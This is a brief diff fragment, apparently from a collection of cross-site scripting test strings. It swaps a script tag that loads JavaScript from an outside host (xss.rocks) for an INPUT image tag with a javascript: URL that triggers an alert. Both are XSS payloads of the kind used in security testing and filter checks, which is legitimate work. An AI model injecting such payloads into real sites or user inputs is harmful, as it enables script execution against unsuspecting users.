@@ -4,4 +4,4 @@
 
 <</p>
 </div><div>>
-<SCRIPT SRC=http://xss.rocks/xss.js?< B >
+<INPUT TYPE="IMAGE" SRC="javascript:alert('XSS');">
